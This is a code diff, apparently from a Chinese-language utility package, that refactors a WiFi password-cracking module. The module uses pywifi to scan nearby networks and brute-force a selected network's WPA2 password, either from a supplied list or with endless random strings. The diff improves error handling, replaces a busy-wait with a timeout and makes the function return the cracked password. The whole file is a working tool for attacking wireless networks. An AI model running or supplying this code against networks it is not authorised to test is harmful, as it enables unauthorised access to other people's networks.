@@ -1,7 +1,8 @@
-import sys
 import time
 import string
 import random
+
+from office.exceptions import MissingDependencyError
 
 
 def _load_pywifi():
@@ -14,10 +15,34 @@ def _load_pywifi():
         import pywifi
         from pywifi import const
     except ImportError as exc:
-        raise ModuleNotFoundError(
+        raise MissingDependencyError(
             "WiFi 相关功能依赖 pywifi，请先安装：pip install pywifi"
         ) from exc
     return pywifi, const
+
+
+def _get_first_interface(wifi):
+    """获取第一个无线网卡，没有可用网卡时给出明确提示。"""
+    interfaces = wifi.interfaces()
+    if not interfaces:
+        raise RuntimeError('未检测到可用的无线网卡，请确认本机有无线网卡且已启用')
+    return interfaces[0]
+
+
+def _wait_until_disconnected(interface, timeout: float = 10.0, interval: float = 0.1) -> bool:
+    """等待网卡断开连接。
+
+    原实现用 ``while interface.status() == 4: pass`` 纯自旋等待，网卡状态异常时
+    会占满一个 CPU 核心且永不返回；这里加 sleep 与超时保护。
+
+    Returns:
+        bool: 在超时前断开返回 True，超时后仍处于连接状态返回 False
+    """
+    waited = 0.0
+    while interface.status() == 4 and waited < timeout:
+        time.sleep(interval)
+        waited += interval
+    return interface.status() != 4
 
 
 # WiFi扫描模块
@@ -26,7 +51,7 @@ def wifi_scan():
     # 初始化wifi
     wifi = pywifi.PyWiFi()
     # 使用第一个无线网卡
-    interface = wifi.interfaces()[0]
+    interface = _get_first_interface(wifi)
     # 开始扫描
     interface.scan()
     for i in range(4):
@@ -57,17 +82,25 @@ def wifi_scan():
 
 # WIFI破解模块
 def wifi_password_crack(wifi_name, pwd_len, pwd_list):
+    """尝试连接指定 WiFi 并返回可用密码。
+
+    Args:
+        wifi_name (str): 目标 WiFi 名称
+        pwd_len (int): 随机密码长度（pwd_list 为空时使用）
+        pwd_list (list): 待尝试的密码列表；为空时随机生成密码持续尝试
+
+    Returns:
+        str | None: 连接成功返回可用密码；密码列表全部试错后返回 None
+    """
     pywifi, const = _load_pywifi()
     # 创建wifi对象
     wifi = pywifi.PyWiFi()
     # 创建网卡对象，为第一个wifi网卡
-    interface = wifi.interfaces()[0]
+    interface = _get_first_interface(wifi)
     # 断开所有wifi连接
     interface.disconnect()
-    # 等待其断开
-    while interface.status() == 4:
-        # 当其处于连接状态时，利用循环等待其断开
-        pass
+    # 等待其断开（带超时，避免无超时的忙等待占满 CPU）
+    _wait_until_disconnected(interface)
     # 创建连接文件（对象）
     profile = pywifi.Profile()
     # wifi名称
@@ -77,49 +110,43 @@ def wifi_password_crack(wifi_name, pwd_len, pwd_list):
     # wifi默认加密算法
     profile.akm.append(const.AKM_TYPE_WPA2PSK)
     profile.cipher = const.CIPHER_TYPE_CCMP
-    while True:
-        if pwd_list:
-            # wifi密码
-            for pwd in pwd_list:
-                profile.key = pwd
-                # 删除所有wifi连接文件
-                interface.remove_all_network_profiles()
-                # 设置新的wifi连接文件
-                tmp_profile = interface.add_network_profile(profile)
-                # 开始尝试连接
-                print(f'\r正在利用密码 {pwd} 尝试破解 ing...')
-                interface.connect(tmp_profile)
-                time.sleep(5)
-                # if time.time() - start_time < 2:
-                if interface.status() == 4:
-                    print(f'\r连接成功！密码为：{pwd}')
-                    sys.exit(0)
-                    # print(start_time)
-                    # 接口状态为4代表连接成功（当尝试时间大于1.5秒之后则为错误密码，经测试测正确密码一般都在1.5秒内连接，若要提高准确性可以设置为2s或以上，相应暴力破解速度就会变慢）
-            print(f'{pwd_list}中，没有合适的密码')
-        else:
-            # wifi密码
-            chars = string.digits + string.ascii_letters
-            pwd = ''.join(random.sample(chars * 10, pwd_len))
-            profile.key = pwd
-            # 删除所有wifi连接文件
-            interface.remove_all_network_profiles()
-            # 设置新的wifi连接文件
-            tmp_profile = interface.add_network_profile(profile)
-            # 开始尝试连接
-            print(f'\r正在利用密码 {pwd} 尝试破解 ing...')
-            interface.connect(tmp_profile)
-            time.sleep(5)
-            # if time.time() - start_time < 2:
-            if interface.status() == 4:
+
+    def try_connect(pwd):
+        """用指定密码尝试连接，返回是否连接成功。
+
+        接口状态为 4 代表连接成功（当尝试时间大于 1.5 秒之后则为错误密码，
+        经测试正确密码一般都在 1.5 秒内连接；若要提高准确性可以调整为 2s 或
+        以上，相应的暴力破解速度就会变慢）。
+        """
+        profile.key = pwd
+        # 删除所有wifi连接文件
+        interface.remove_all_network_profiles()
+        # 设置新的wifi连接文件
+        tmp_profile = interface.add_network_profile(profile)
+        # 开始尝试连接
+        print(f'\r正在利用密码 {pwd} 尝试破解 ing...')
+        interface.connect(tmp_profile)
+        time.sleep(5)
+        return interface.status() == 4
+
+    if pwd_list:
+        for pwd in pwd_list:
+            if try_connect(pwd):
                 print(f'\r连接成功！密码为：{pwd}')
-                sys.exit(0)
-                # print(start_time)
-                # 接口状态为4代表连接成功（当尝试时间大于1.5秒之后则为错误密码，经测试测正确密码一般都在1.5秒内连接，若要提高准确性可以设置为2s或以上，相应暴力破解速度就会变慢）
+                return pwd
+        print(f'{pwd_list}中，没有合适的密码')
+        return None
+
+    chars = string.digits + string.ascii_letters
+    while True:
+        pwd = ''.join(random.sample(chars * 10, pwd_len))
+        if try_connect(pwd):
+            print(f'\r连接成功！密码为：{pwd}')
+            return pwd
 
 
 # 主函数
-def pwd4wifi_service(pwd_len, pwd_list):
+def pwd4wifi_service(pwd_len, pwd_list=None):
     # 退出标致
     exit_flag = 0
     # 目标编号
@@ -164,7 +191,9 @@ def pwd4wifi_service(pwd_len, pwd_list):
             # t2 = threading.Thread(target=wifi_password_crack, args=(wifi_list[target_num][1], pwd_len,))  # target是要执行的函数名（不是函数），args是函数对应的参数，以元组的形式存在
             # t1.start()
             # t2.start()
-            wifi_password_crack(wifi_list[target_num][1], pwd_len, pwd_list)
+            cracked_pwd = wifi_password_crack(wifi_list[target_num][1], pwd_len, pwd_list)
+            if cracked_pwd is None:
+                print('未找到可用的密码')
             print('-' * 38)
             exit_flag = 1
         except Exception as e:
